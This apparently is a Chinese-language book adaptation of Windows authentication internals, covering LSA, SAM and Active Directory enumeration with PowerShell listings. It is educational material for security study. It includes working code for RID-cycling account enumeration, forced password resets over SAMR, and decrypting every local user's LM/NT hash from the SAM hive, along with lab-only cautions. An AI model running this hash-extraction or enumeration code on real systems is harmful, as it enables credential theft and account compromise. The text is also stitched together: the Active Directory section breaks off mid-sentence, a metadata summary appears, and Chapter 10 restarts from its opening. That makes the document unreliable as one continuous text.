+前面“名称查找与映射”一节介绍了 RID 枚举。它利用 LSA 名称查找接口，将一组候选 SID 映射为账户名称，从而识别目标域中存在的用户或组；这一过程不要求调用者拥有 SAMR 中用于枚举账户的权限。代码清单 10-37 展示了原书中的实现思路。该示例应仅在授权实验环境中使用，同时要注意目标系统的匿名访问限制、远程策略权限和审计配置都会影响结果。
+
+
+
+
+```
+PS> function Get-SidNames {
+     param(
+      ❶ [string]$Server,
+         [string]$Domain,
+         [int]$MinRid = 500,
+         [int]$MaxRid = 1499
+     )
+     if ("" -eq $Domain) {
+        $Domain = $Server
+     }
+❷ Use-NtObject($policy = Get-LsaPolicy -SystemName $Server -Access 
+LookupNames) {
+     ❸ $domain_sid = Get-LsaSid $policy "$Domain\" 
+     ❹ $sids = $MinRid..$MaxRid | ForEach-Object {
+           Get-NtSid -BaseSid $domain_sid -RelativeIdentifier $_
+       }
+     ❺ Get-LsaName -Policy $policy -Sid $sids | Where-Object NameUse 
+-ne "Unknown" 
+    }
+}
+
+❻ PS> Get-SidNames -Server "CINNABAR" | Select-Object QualifiedName, Sddl
+QualifiedName               Sddl
+-------------               ----
+CINNABAR\Administrator      S-1-5-21-2182728098-2243322206-2265510368-500
+CINNABAR\Guest              S-1-5-21-2182728098-2243322206-2265510368-501
+CINNABAR\DefaultAccount     S-1-5-21-2182728098-2243322206-2265510368-503
+CINNABAR\WDAGUtilityAccount S-1-5-21-2182728098-2243322206-2265510368-504
+CINNABAR\None               S-1-5-21-2182728098-2243322206-2265510368-513
+CINNABAR\LocalAdmin         S-1-5-21-2182728098-2243322206-2265510368-1000
+```
+
+
+*代码清单 10-37：一个简单的RID循环枚举实现*
+
+函数接收目标服务器、域名称以及 RID 检查范围等参数❶。示例将范围默认设为 500 至 1499；这只是实验中选取的范围，并不能保证覆盖目标环境中的所有账户或组。
+
+随后，脚本打开目标系统的 LSA 策略对象，并请求 `LookupNames` 访问权❷。它先将域名称解析为域 SID❸，再根据给定 RID 范围构造候选 SID，并批量查询对应名称❹。返回结果中的 `NameUse` 用于说明 SID 对应的对象类别；值为 `Unknown` 表示此次查找未能将该 SID 映射到已知名称❺。过滤这些结果后，就能看到成功解析的账户或组。
+
+最后，示例连接到另一台实验计算机执行查询❻。是否能够成功取决于调用者是否能够建立远程连接、通过身份验证，并获得目标 LSA 策略对象所需的访问权。RID 枚举并不是绕过认证的方式，也不意味着任何经过身份验证的普通用户都能在所有 Windows 配置中执行此查询。
+
+#### 强制更改用户密码
+
+前面介绍 SAM 用户对象时，已经区分了 `ChangePassword` 和 `ForcePasswordChange`。后者允许获授权的管理主体在不知道旧密码的情况下重设账户密码。代码清单 10-38 展示了如何通过 SAMR 用户对象执行这一管理操作。
+
+
+
+
+```
+PS> function Get-UserObject([string]$Server, [string]$User) {
+     Use-NtObject($sam = Connect-SamServer -ServerName $Server) {
+         Use-NtObject($domain = Get-SamDomain -Server $sam -User) {
+             Get-SamUser -Domain $domain -Name $User -Access ForcePasswordChange
+          }
+      }
+}
+
+PS> function Set-UserPassword([string]$Server, [string]$User, [bool]$Expired) {
+     Use-NtObject($user_obj = Get-UserObject $Server $User) {
+         $pwd = Read-Host -AsSecureString -Prompt "New Password"
+         $user_obj.SetPassword($pwd, $Expired)
+     }
+}
+```
+
+
+*代码清单 10-38：通过SAM远程服务强制更改用户密码*
+
+首先定义辅助函数，在指定服务器上连接 SAM、打开相应域，再以 `ForcePasswordChange` 访问权请求目标用户对象。如果用户对象的 DACL 没有向调用者授予该权限，打开操作就会失败。
+
+随后，设置密码的函数通过控制台读取新密码，并以 `SecureString` 形式传递给用户对象的 `SetPassword` 方法。`Expired` 参数用于控制是否要求用户在后续登录时更改密码。这里演示的是管理员重设密码的管理路径，与要求用户提供旧密码的自助式密码更改不同。
+
+我们可以通过以管理员身份运行代码清单 10-39中的脚本来测试密码设置函数。
+
+
+
+
+```
+PS> Set-UserPassword -Server $env:COMPUTERNAME "user"
+New Password: *********
+```
+
+
+*代码清单 10-39：在当前计算机上设置用户密码*
+
+本例中的调用者通过目标计算机上的本地管理员权限获得 `ForcePasswordChange`。对远程计算机执行相同操作时，必须使用远程服务器认可的身份进行连接，并且该身份需要在目标用户对象的安全描述符上获得相应权限。是否属于本地管理员只是常见的授权途径之一，真正决定操作能否执行的是目标对象授予的访问权及服务器端策略。
+
+#### 提取所有本地用户哈希
+
+前面已经介绍了 SAM 账户记录中密码验证材料的存储结构及其保护层次。代码清单 10-40 将前述解析逻辑组合起来，对本地账户记录进行汇总。需要强调，输出是密码验证哈希，不是用户明文密码；取得这些材料会显著增加账户遭受离线猜测或凭据重用攻击的风险。此类检查只应在隔离实验或经授权的取证环境中进行，并应妥善保护输出数据。
+
+
+
+
+```
+❶ PS> function Get-PasswordHash {
+    param(
+        [byte[]]$Pek,
+        $Key,
+        $Rid,
+        [switch]$LmHash
+    )
+    $index = 14
+    $type = 2
+    if ($LmHash) {
+        $index = 13
+        $type = 1
+    }
+    $hash_enc = Get-VariableAttribute $key -Index $Index
+    if ($null -eq $hash_enc) {
+        return @()
+    }
+    $hash_dec = Unprotect-PasswordHash -Key $Pek -Data $hash_enc -Rid $Rid
+-Type $type
+    if ($hash_dec.Length -gt 0) {
+        Unprotect-PasswordHashDES -Hash $hash_dec -Rid $Rid
+    }
+}
+
+❷ PS> function Get-UserHashes {
+    param(
+        [Parameter(Mandatory)]
+        [byte[]]$Pek,
+        [Parameter(Mandatory, ValueFromPipeline)]
+        $Key
+    )
+
+    PROCESS {
+        try {
+            if ($null -eq $Key["V"]) {
+                return
+            }
+            $rid = [int]::Parse($Key.Name, "HexNumber")
+            $name = Get-VariableAttribute $key -Index 1
+
+            [PSCustomObject]@{
+                Name=[System.Text.Encoding]::Unicode.GetString($name)
+                LmHash = Get-PasswordHash $Pek $key $rid -LmHash
+                NtHash = Get-PasswordHash $Pek $key $rid
+                Rid = $rid
+            }
+        } catch {
+            Write-Error $_
+        }
+    }
+}
+
+❸ PS> $pek = Unprotect-PasswordEncryptionKey
+❹ PS> ls "SEC:\SAM\SAM\Domains\Account\Users" | Get-UserHashes $pek
+Name               LmHash NtHash                  Rid
+----               ------ ------                  ---
+Administrator                                     500
+Guest                                             501
+DefaultAccount                                    503
+WDAGUtilityAccount        {125, 218, 222, 22...}  504
+admin                     {81, 26, 59, 38...}     1001
+```
+
+
+*代码清单 10-40：解密所有本地用户的密码哈希*
+
+第一个函数负责从单条用户记录中定位相应的密码验证字段❶。根据是否指定 `LmHash`，它选择 LM 或 NT 对应的数据索引和类型标识，再将数据交给前面介绍的格式处理函数。第二个函数则负责读取账户 RID、用户名及对应的验证材料，并整理成便于查看的结果对象❷。
+
+示例先取得用于处理账户记录的 PEK❸，再枚举本地用户记录并逐条传入汇总函数❹。输出中的 LM 和 NT 字段分别代表不同类型的密码验证材料；空字段表示该账户记录没有提供相应数据，并不表示账户没有密码。请勿将这些哈希导出到普通日志、共享目录或未经保护的文件中。
+
+### 总结
+
+本章首先区分了独立计算机、本地域、企业域和域林，说明账户身份与信任关系如何构成 Windows 身份验证体系的基础。随后，我们使用 PowerShell 检查本地用户、组及其 SID，并介绍本地账户的创建、组成员关系和账户状态。
+
+接着，本章转向 LSA 策略数据库，区分登录权利与系统特权，并介绍 LSA 账户对象、Secret 对象和受信任域对象。通过 SAMR 与 LSA 远程策略接口，可以在授权范围内查询或管理本地账户、账户权利、秘密和信任信息。这里还说明了 SAMR Group 与 Alias 的区别：Windows 管理工具中常见的本地组，通常对应 SAMR 的 Alias 对象。
+
+本章最后介绍 SAM 与 SECURITY 配置单元的本地存储结构，解释账户记录、Boot Key、PEK、密码验证材料和 LSA Secrets 之间的关系，并通过示例说明这些内部数据如何受到额外保护。注册表结构属于 Windows 内部实现细节；理解其组织方式有助于理解安全体系，但直接访问其中的凭据材料不应成为常规管理方式。
+
+下一章将从本地账户与策略转向 Active Directory，介绍域目录如何保存用户、组、计算机和信任关系，以及目录对象如何通过 LDAP 等协议提供访问。
+
+## 第 11 章 Active Directory
+
+上一章介绍了本地域中的身份验证配置。本章将转向企业网络域，说明 Active Directory 如何存储域中的用户和组配置。我们会先使用 PowerShell 检查域配置，并枚举其中的信任关系、用户和组；随后再分析 Active Directory 的内部结构，以及如何通过网络访问目录中的原始信息。
+
+了解 Active Directory 的结构后，我们还会进一步考察 Windows 如何控制对这些信息的读取和修改。与 Windows 的许多其他组件一样，Active Directory 使用安全描述符定义访问权限，并据此允许或拒绝访问。
+
+### Active Directory 简史
+
+在 Windows 2000 之前，Windows NT 企业网络域使用域控制器上的 SAM 数据库维护域用户和组。域成员通过 Netlogon 相关机制与域控制器协作完成域身份验证，传统 NTLM 认证依赖基于 MD4 的 NT 密码哈希。管理员可以通过上一章介绍的 SAM 远程管理接口维护域账户。
+
+Windows 2000 引入 Active Directory 目录服务，并将 Kerberos 纳入 Windows 域身份验证体系，改变了域账户的存储、查询和认证方式。Netlogon 并没有因此被淘汰：它仍负责域控制器定位、机器安全通道及适用的传递认证等任务。Kerberos 与 Netlogon 在现代域环境中承担不同职责，不能简单理解为新旧协议之间的替代关系。
+
+与传统 SAM 账户数据库相比，Active Directory 是通用目录服务，能够存储多种类型的目录对象及其属性。除了用户、组和计算机账户，目录还可以保存组织单位、站点、服务连接点及其他应用程序对象。管理员可以扩展目录架构，为对象增加适用的属性和类定义；也可以通过对象的安全描述符，将特定目录对象或属性的管理职责委派给不同主体。目录中保存的信息可以参与应用程序的授权决策，但目录属性本身并不会自动转化为 Windows 访问令牌中的权限。
+
+Active Directory 数据库保存在域控制器本地，客户端和管理工具通常通过轻量级目录访问协议（Lightweight Directory Access Protocol，LDAP）查询和修改目录对象。LDAP 通常使用 TCP 389；启用 LDAP over TLS（LDAPS）时通常使用 TCP 636。域控制器之间的目录复制则使用其他专门协议和机制，不能把 LDAP 查询与 AD 复制视为同一操作。
+
+LDAP 的设计受到 X.500 目录服务模型的影响。X.500 定义了目录信息树、对象名称及目录访问等概念；LDAP 提供了更轻量的网络访问协议。X.509 证书格式也与 X.500 命名和目录概念有历史联系，但证书编码与 LDAP 目录查询是不同的技术。
+
+
+### 探索 Active Directory 域与 PowerShell
+
+让我们从域配置的高层概览开始探索 Active Directory。图 11-1 展示了一个示例林（当然，你的配置可能有所不同）。
+
+![img](./image/03.PART%20III%20THE%20LOCAL%20SECURITY%20AUTHORITY%20AND%20AUTHENTICATION/Figure11-1.webp)
+
+图 11-1：一个 Windows 林示例
+
+为了探索这个林，我们将运行各种 PowerShell 命令来枚举其域、用户、组和设备。如果你想跟着操作，可以在附录 A 中找到类似域配置的设置说明。
+
+#### 远程服务器管理工具
+
+Windows 提供的 Active Directory PowerShell 模块封装了常见的目录管理操作，例如查询林、域、用户、组和计算机对象。该模块包含在远程服务器管理工具（Remote Server Administration Tools，RSAT）的 AD DS 与 AD LDS 工具功能中。域控制器通常已安装相应管理工具；管理工作站则可以按需安装 RSAT，不必为了运行这些命令而将客户端提升为域控制器。
+
+运行本章示例前，需要确认系统已安装 Active Directory PowerShell 模块。较新的 Windows 客户端版本可通过“可选功能”安装 RSAT；较旧版本的安装方式则可能不同。代码清单 11-1 使用 Windows Capability 接口查找并安装 AD DS 与 AD LDS 管理工具。实际可用的功能名称和安装方式取决于 Windows 版本及系统更新状态。
+
+
+
+
+```
+PS> $cap_name = Get-WindowsCapability -Online |
+Where-Object Name -Match 'Rsat.ActiveDirectory.DS-LDS.Tools'
+PS> Add-WindowsCapability -Name $cap_name.Name -Online
+```
+
+
+*代码清单 11-1：安装远程服务器管理工具*
+
+本节示例需要能够连接到 Active Directory 域，并使用具备相应目录读取权限的账户执行。可以在附录 A 所述的实验域中运行；如果计算机未加入域，也可以在已配置 DNS、网络连通性和适当凭据的情况下显式指定目标域控制器。
+
+#### 基本林和域信息
+
+首先收集当前连接环境中的林和域信息。代码清单 11-2 假定命令在示例林的根域 *mineral.local* 中执行，并使用当前登录凭据查询 Active Directory。若在多域或多林环境中操作，应留意命令实际连接的域控制器和查询范围。
+
+
+
+
+```
+❶ PS> $forest = Get-ADForest
+❷ PS> $forest.Domains
+mineral.local
+sales.mineral.local
+engineering.mineral.local
+
+❸ PS> $forest.GlobalCatalogs
+PRIMARYDC.mineral.local
+SALESDC.sales.mineral.local
+ENGDC.engineers.mineral.local
+
+❹ PS> Get-ADDomain | Format-List PDCEmulator, DomainSID, DNSRoot, NetBIOSName
+PDCEmulator : PRIMARYDC.mineral.local
+DomainSID   : S-1-5-21-1195776225-522706947-2538775957
+DNSRoot     : mineral.local
+NetBIOSName : MINERAL
+
+❺ PS> Get-ADDomainController | Select-Object Name, Domain
+Name      Domain
+----      ------
+PRIMARYDC mineral.local
+
+❻ PS> Get-ADTrust -Filter * | Select-Object Target, Direction, TrustType
+Target                     Direction       TrustType
+------                     ---------       ---------
+engineering.mineral.local  BiDirectional   Uplevel
+sales.mineral.local        BiDirectional   Uplevel
+```
+
+
+*代码清单 11-2：列出有关林和域的一些基本信息*
+
+首先，使用 `Get-ADForest` 获取当前林的信息❶。返回对象包含多个林级属性，其中 `Domains` 列出林中的域 DNS 名称❷；`GlobalCatalogs` 则列出承担全局编录（Global Catalog，GC）角色的域控制器❸。GC 保存本域的完整目录数据，以及林中其他域对象的部分属性集合，可用于林范围的目录搜索。
+
+随后使用 `Get-ADDomain` 查询当前域的信息❹。示例选择了四个属性。`PDCEmulator` 表示当前域中承担 PDC 模拟器操作主机角色的域控制器。传统 Windows NT 域曾采用主域控制器和备份域控制器模型；Active Directory 则允许多个域控制器共同处理目录读写和身份验证请求，不再依赖单一 PDC 作为唯一权威数据库。
+
+不过，PDC 模拟器仍承担若干重要职责。例如，域控制器在处理密码验证失败时，可以联系 PDC 模拟器检查密码是否刚刚发生更改；密码更改也会触发向 PDC 模拟器的优先复制通知。因此，PDC 模拟器对密码相关操作具有特殊地位，但不能简单说所有密码更改都必须先在 PDC 模拟器上完成。它还承担时间同步、账户锁定处理和部分旧版客户端兼容等职责。
+
+`DomainSID` 是该域中用户、组和计算机等安全主体 SID 的共同前缀，后面再附加各对象的 RID。它与第 10 章介绍的本地账户域 SID 具有相同的 SID 结构，但作用范围是整个 AD 域。`DNSRoot` 和 `NetBIOSName` 分别表示域的 DNS 名称和 NetBIOS 名称；后者用于兼容传统 Windows 命名方式。
+
+用户账户可以通过不同名称形式表示。用户主体名称（User Principal Name，UPN）通常采用 `alice@mineral.local` 的格式；传统的下级登录名（Down-Level Logon Name）则采用 `MINERAL\\alice` 的格式。两者是同一账户的不同登录名称表示方式，并不意味着账户在目录中有两份独立记录。实际登录时可使用哪种名称，取决于登录界面、认证协议及域配置。
+
+随后使用 `Get-ADDomainController` 列出当前域中的域控制器❺。本例只返回 `PRIMARYDC`。域控制器为域目录和身份验证服务提供支持；一个域可以部署多台域控制器，以提高可用性并分担请求。
+
+`Get-ADTrust` 可用于查询当前域对象所记录的信任关系❻。本例显示两个双向信任。`Uplevel` 表示对端是基于 Active Directory 的 Windows 域；`Downlevel` 则表示传统 Windows NT 域类型。`Direction` 是从当前查询域的角度解释的信任方向，`TrustType` 表示信任类别。单凭这两个字段不能完整判断父子域、快捷、外部或林信任的所有属性；查询当前域的信任对象，也不等于已经枚举整个林中的全部认证路径。
+
+#### 用户
+
+现在，我们列出存储在Active Directory服务器上的用户账户信息。我们可以使用Get-ADUser命令来实现，如代码清单 11-3所示。
+
+
+
+
+```
+PS> Get-ADUser -Filter * | Select-Object SamAccountName, Enabled, SID
+SamAccountName Enabled SID
+-------------- ------- ---
+Administrator     True S-1-5-21-1195776225-522706947-2538775957-500
+Guest            False S-1-5-21-1195776225-522706947-2538775957-501
+krbtgt           False S-1-5-21-1195776225-522706947-2538775957-502
+bob               True S-1-5-21-1195776225-522706947-2538775957-1108
+alice             True S-1-5-21-1195776225-522706947-2538775957-1110
+```
+
+
+*代码清单 11-3：显示Active Directory服务器上的用户*
+
+`Get-ADUser` 与 `Get-LocalUser` 的用途相似，但前者针对目录中的用户对象执行查询，通常需要指定 LDAP 过滤表达式或 AD PowerShell 过滤器。代码清单 11-3 使用 `-Filter *` 请求当前查询范围内的所有用户。真实企业目录可能包含大量账户，应使用筛选条件和搜索基点缩小查询范围。
+
+输出显示 `SamAccountName`、账户启用状态和 SID。域用户 SID 通常以当前域的 `DomainSID` 为前缀，最后的 RID 用于区分域内对象。需要注意，默认的 `Get-ADUser` 输出属性有限；如需其他属性，应显式使用 `-Properties` 请求。
+
+Active Directory 不会以可供 LDAP 客户端直接读取的明文属性保存用户密码。域账户的密码验证材料由目录服务以受保护的形式维护，并通过受限的认证与复制机制处理。拥有普通目录读取权限，并不意味着可以读取这些密码验证材料；但具有足够目录复制权限或能够访问域控制器备份的主体，可能获得高度敏感的凭据数据。
+
+#### 组
+
+要列出Active Directory服务器中的安全组，我们可以使用Get-ADGroup命令（代码清单 11-4）。
+
+
+
+
+```
+PS> Get-ADGroup -Filter * | Select-Object SamAccountName, SID, GroupScope
+SamAccountName    SID                                           GroupScope
+--------------    ---                                           ----------
+Administrators    S-1-5-32-544                                  DomainLocal
+Users             S-1-5-32-545                                  DomainLocal
+Guests            S-1-5-32-546                                  DomainLocal
+--snip--
+Enterprise Admins S-1-5-21-1195776225-522706947-2538775957-519  Universal
+Cert Publishers   S-1-5-21-1195776225-522706947-2538775957-517  DomainLocal
+Domain Admins     S-1-5-21-1195776225-522706947-2538775957-512  Global
+Domain Users      S-1-5-21-1195776225-522706947-2538775957-513  Global
+--snip--
+```
+
+
+*代码清单 11-4：显示Active Directory服务器上的组*
+
+输出同时包含 *BUILTIN* 域中的组（例如 *BUILTIN\\Administrators*）和当前 AD 域中的组（例如 *Enterprise Admins*）。可以通过 SID 前缀区分它们：本例的域 SID 前缀为 `S-1-5-21-1195776225-522706947-2538775957`；而 BUILTIN 组使用固定的 `S-1-5-32` 前缀。
+
+域控制器上的 `Builtin` 容器保存该域控制器所提供的内置本地组。这些组用于保护域控制器本机资源，与成员计算机各自的本地内置组不是同一份成员关系。即使组名和众所周知的 SID 相同，也不能据此推断域控制器上的成员分配会自动出现在所有域成员计算机的本地组中。域安全组最终是否进入某个访问令牌，还取决于账户所在域、组作用域、成员关系和认证过程。
+
+AD 安全组具有三种常见作用域：全局、通用和域本地。它们主要规定组成员可以来自哪些账户范围，以及组可以在哪些资源域中用于授权；作用域并不决定 LDAP 客户端能否查询该组对象。
+
+- **全局组（Global）**：通常包含同一域中的用户、计算机和全局组，可用于对其他受信任域中的资源进行授权。
+- **通用组（Universal）**：可以包含林中不同域的账户、全局组和通用组，适用于林内及满足信任条件的跨林授权。其成员关系信息会参与全局编录相关处理。
+- **域本地组（Domain Local）**：可以包含适用信任范围内的账户及其他组，主要用于授权本域中的资源。
+
+这些规则决定成员关系和授权范围，但不应将组作用域理解为资源访问权限本身。最终访问仍由目标资源的 ACL、访问令牌和请求权限共同决定。SAMR 的 Group 与 Alias 对象是另一套管理接口中的对象类型，不应与 AD 的三种组作用域直接一一对应。
+
+以默认的 *Enterprise Admins* 和 *Domain Admins* 为例。*Enterprise Admins* 定义在林根域中，默认采用通用作用域，主要用于林级管理。其成员关系受通用组规则约束；它在默认安全配置下拥有广泛的林级管理权限，但具体操作仍受目录对象 ACL、委派设置和安全保护机制约束。
+
+*Domain Admins* 则是每个域各自维护的全局安全组。其成员必须符合全局组的成员规则，默认情况下在所属域内拥有重要的管理能力。其他域可以在适用的信任与授权场景中引用该组，但不能因此认为它在其他域自动具有同等的管理员权限。需要区分组成员资格、默认权限分配和目标资源上的实际有效权限。
+
+在 SAMR 接口中，域本地组通常以 Alias 对象表示，而全局组和通用组则以 Group 对象表示。这种划分与前一章本地 SAM 中 Group 和 Alias 的区别有关，但 AD 目录本身的组作用域语义更丰富。SAMR Group 的成员操作使用域内 RID 表示成员，因此不能简单通过这组接口完成所有跨域通用组成员管理。管理 Active Directory 组时，应优先使用 AD 管理接口，例如 Active Directory PowerShell 模块或 LDAP，而不是把 SAMR 当作完整的 AD 组管理接口。
+
+你可以使用 `Get-ADGroupMember` 命令列出 Active Directory 服务器组的成员，如 代码清单 11-5 所示。
+
+
+
+
+```
+PS> Get-ADGroupMember -Identity Administrators | Select Name, objectClass
+Name              objectClass
+----              -----------
+Domain Admins     group
+Enterprise Admins group
+Administrator     user
+
+PS> Get-LocalGroupMember -Name Administrators
+ObjectClass Name                   PrincipalSource
+----------- ----                   ---------------
+Group       MINERAL\Domain Admins  ActiveDirectory
+User        MINERAL\alice          ActiveDirectory
+User        GRAPHITE\admin         Local
+User        GRAPHITE\Administrator Local
+```
+
+
+*代码清单 11-5：显示加入域后的* Administrators *组成员*
+
+第一条命令查询的是域控制器上 *BUILTIN\\Administrators* 组的成员。该组属于域控制器自己的内置组，其成员关系用于控制域控制器本机的管理权限；用户只有在以相应身份登录或访问该域控制器时，才会在目标计算机的安全上下文中体现这项成员关系。
+
+将计算机加入域后，成员计算机仍保留自己的本地组。域管理员可以把域组加入某台成员计算机的本地 *BUILTIN\\Administrators* 组。第二条命令展示的正是当前这台计算机的本地 Administrators 成员，其中包含域 *Domain Admins*、其他域主体以及本地账户。这是成员计算机常见的默认配置，但可以通过本地管理或组策略改变。域用户是否在某台计算机上获得本地管理员权限，必须检查该计算机实际的本地组成员关系和当前令牌，不能只根据其域组名称推断。
+
+#### 计算机
+
+计算机加入域时，目标域中需要存在与该计算机对应的计算机账户。计算机账户是一个独立的目录安全主体，与执行域加入操作的用户账户不同。域加入成功后，成员计算机会保存与该账户对应的机器凭据，并以计算机身份向域服务进行身份验证，例如建立 Netlogon 安全通道或访问适用的域资源。用户随后登录该计算机时，使用的则是用户自己的账户身份；机器身份验证与用户身份验证是两个独立过程。
+
+你可以使用 `Get-ADComputer` 命令列出 Active Directory 服务器上的计算机账户，如 代码清单 11-6 所示。
+
+
+
+
+```
+PS> Get-ADComputer -Filter * | Select-Object SamAccountName, Enabled, SID
+SamAccountName Enabled SID
+-------------- ------- ---
+PRIMARYDC$        True S-1-5-21-1195776225-522706947-2538775957-1000
+GRAPHITE$         True S-1-5-21-1195776225-522706947-2538775957-1104
+CINNABAR$         True S-1-5-21-1195776225-522706947-2538775957-1105
+TOPAZ$            True S-1-5-21-1195776225-522706947-2538775957-1106
+PYRITE$           True S-1-5-21-1195776225-522706947-2538775957-1109
+HEMATITE$         True S-1-5-21-1195776225-522706947-2538775957-1113
+```
+
+
+*代码清单 11-6：显示计算机账户的 SID*
+
+ 结尾，例如 `GRAPHITE---
+summary: 《Windows Security Internals》第3卷围绕本地安全机构（LSA）与 Windows 身份验证体系展开，介绍 SAM/SECURITY 数据库、LSA Secrets、SSPI/SSP、Active Directory 目录结构与安全描述符、交互式登录、NTLM 与中继、Kerberos 票据与委派，以及协商身份验证、凭据保护、审计和实验域搭建。
+---
+
+## 10. Windows 身份验证
+
+Windows 身份验证的任务是确认用户或其他安全主体的身份，并为后续操作建立相应的安全上下文。以交互式登录为例，用户提交凭据后，系统调用适用的身份验证组件验证凭据；验证成功后，LSA 建立登录会话，并根据认证结果及本机安全策略创建访问令牌。进程随后在该令牌所代表的安全上下文中运行，系统据此执行后续授权检查。
+
+身份验证与授权是两个不同阶段：身份验证回答“当前主体是谁”，授权则判断该主体是否可以执行某项操作。成功通过身份验证，并不意味着主体自动获得对所有本地或远程资源的访问权限。
+
+Windows 身份验证由多个相互协作的组件和接口构成。本章及下一章介绍身份验证的基本概念、本地账户与安全策略的存储方式，以及如何检查这些配置。随后将讨论交互式登录，即用户登录 Windows 并建立本地会话的过程。后续章节转向网络身份验证：客户端通过网络向远程服务证明身份，服务再根据建立的安全上下文执行授权检查。例如，客户端通过 SMB 访问文件共享时，文件服务器必须确认请求代表哪个安全主体，并判断该主体是否有权访问共享及其文件。
+
+本章先区分本地身份验证与域身份验证，再介绍本地账户及安全策略的存储位置，以及如何通过 PowerShell 查询这些配置。随后将进一步介绍本地账户数据库的组织方式，以及 Windows 如何保存和使用密码验证材料。
+
+涉及域身份验证的实验需要相应的域环境。可以按照附录 A 建立独立的域网络虚拟机；本章中的许多本地账户示例则不依赖域。凡是需要域控制器或域账户的命令，都应在具备相应配置的实验环境中执行。命令输出可能因 Windows 版本、账户状态和实验环境而异，阅读时应重点理解其反映的安全机制，而不是将示例输出视为固定结果。
+
+### 补充原理：Windows 身份验证体系的分层
+
+本卷会反复出现一些名称相近、职责却不同的组件：LSA、LSASS、Authentication Package、SSP、SSPI，以及负责对象访问检查的 SRM。它们共同构成 Windows 安全体系，但分别处于不同层次，不能将它们视为同一种服务或相互替代的接口。
+
+![Windows 身份验证体系：登录与网络安全上下文](./image/diagrams/windows-authentication-architecture.svg)
+
+*补充示意图：本地登录接口和网络安全接口具有不同入口，可利用共同的身份验证组件和安全策略。应用安全上下文与内核令牌并非同一种对象；图示为职责关系，不表示所有调用都必须经过同一条内部函数路径。*
+
+| 名称 | 所在层次与职责 |
+| --- | --- |
+| LSASS（Local Security Authority Subsystem Service） | Windows 系统进程，承载 LSA 相关服务及安全组件 |
+| LSA（Local Security Authority） | 本地安全机构，负责本地安全策略、登录会话和身份验证协调等安全职能 |
+| Authentication Package（AP） | 处理提交给 LSA 的登录认证信息，并返回建立登录会话和访问令牌所需的身份资料 |
+| SSP（Security Support Provider） | 向应用提供安全上下文及身份验证、完整性和机密性等安全服务 |
+| SSP/AP | 同时实现 SSP 接口和身份验证包接口的安全组件 |
+| SSPI（Security Support Provider Interface） | 应用调用安全包的编程接口，本身不是身份验证协议或安全包 |
+| SRM（Security Reference Monitor） | Windows 内核安全机制的一部分，依据令牌和安全描述符执行对象访问检查等操作 |
+
+理解这些组件时，可以从应用程序要完成的任务出发。用户登录 Windows 时，Winlogon 等登录组件会将凭据交给 LSA 的登录认证路径，由适用的身份验证包处理。SMB 客户端或 HTTP 应用需要与远程服务建立安全上下文时，则通常通过 SSPI 调用适用的 SSP。两种场景可能使用同一套 Kerberos 实现，但调用入口、处理过程和返回结果并不相同。
+
+身份验证包需要相应的账户信息和认证依据。本地账户通常由本机 SAM 管理；域账户则由 Active Directory 域服务及相应的认证协议提供支持，例如 Kerberos 身份验证需要与域控制器上的 KDC 交互。登录权利等本机安全策略仍由目标计算机评估。LSA 不会仅凭账户名称决定主体能够访问哪些资源；同样，域控制器也不会直接裁决每一次本地文件访问。
+
+例如，Alice 完成域登录后，系统为她建立本地登录会话，并创建供其进程使用的访问令牌。随后，她访问文件服务器时，SMB 客户端通过 SSPI 使用 Kerberos 建立网络安全上下文。文件服务器验证收到的认证信息，并在服务器端建立代表 Alice 的安全上下文，再依据服务器本地的授权规则检查文件访问请求。客户端的本地内核访问令牌不会作为一个完整对象通过网络传递给服务器。
+
+参考：[Windows Authentication Architecture](https://learn.microsoft.com/en-us/windows-server/security/windows-authentication/windows-authentication-architecture)、[LSA Authentication Model](https://learn.microsoft.com/en-us/windows/win32/secauthn/lsa-authentication-model)、[SSP/AP](https://learn.microsoft.com/en-us/windows/win32/secauthn/security-support-provider-authentication-packages)、[SSPI Architecture](https://learn.microsoft.com/en-us/windows-server/security/windows-authentication/security-support-provider-interface-architecture)。
+
+### 域身份验证
+
+Windows 既支持由本机 SAM 管理的本地账户，也支持由 Active Directory 管理的域账户。两种账户模型的身份信息、认证材料和管理范围不同。无论采用哪一种方式，身份验证都用于确认主体身份；身份验证成功后，系统仍需依据登录策略和资源访问规则决定主体能够执行哪些操作。理解后续的账户存储与认证机制之前，先要区分独立计算机和企业域中的账户模型。
+
+![Windows 身份验证与授权的区别](./image/diagrams/authentication-authorization.svg)
+
+*补充示意图：以正常 Windows 登录及后续资源访问为例；网络服务可能建立不同类型的安全上下文。*
+
+#### 本地身份验证
+
+未加入 Active Directory 域的 Windows 计算机仍具有自己的本地账户和组命名空间，如图 10-1 所示。为便于与 AD 域对照，原书将这一范围称为“本地域”；这里的“本地域”是描述本机账户管理范围的概念，不是一个由域控制器管理的 Active Directory 域。
+
+![img](./image/03.PART%20III%20THE%20LOCAL%20SECURITY%20AUTHORITY%20AND%20AUTHENTICATION/Figure10-1.webp)
+
+图 10-1：独立计算机上的本地域
+
+本地账户和组由当前计算机的安全账户管理器（SAM）维护，其 SID 与该计算机的本地账户数据库相关联。本地安全策略也作用于这台计算机，控制账户权利分配及其他本机安全设置。本地账户并非只能用于物理控制台登录：如果目标计算机上的网络服务允许，远程客户端也可以使用该计算机的本地账户进行身份验证。图 10-1 中的计算机名为 *GRAPHITE*，因此本地账户可以使用 `GRAPHITE\用户名` 的形式表示。
+
+#### 企业网络域
+
+图 10-2 展示了下一级别的复杂性，即企业网络域。
+
+![img](./image/03.PART%20III%20THE%20LOCAL%20SECURITY%20AUTHORITY%20AND%20AUTHENTICATION/Figure10-2.webp)
+
+图 10-2：单一企业网络域
+
+Active Directory 域将域用户、组和计算机账户等目录对象集中存储在域目录中，并由域控制器提供目录和身份验证服务。加入域的计算机仍保留自己的本地账户数据库；本地账户与域账户是两套不同的身份。域用户登录时，Windows 根据登录类型和所采用的协议与相应的认证组件交互，例如 Kerberos 身份验证会使用域控制器上的 KDC。无法联系域控制器时，交互式登录还可能使用此前缓存的域登录验证信息，这与在线联系 KDC 完成身份验证并不是同一过程。后续章节将分别介绍交互式登录和 Kerberos 的具体机制。
+
+一个域可以部署多台域控制器，它们利用 AD 复制机制同步目录数据。由于复制需要时间，各 DC 的数据不一定在每个瞬间完全一致。部署多台可用 DC 有助于避免单台服务器故障导致域服务中断，但实际可用性还取决于网络连接、站点配置及复制健康状况。
+
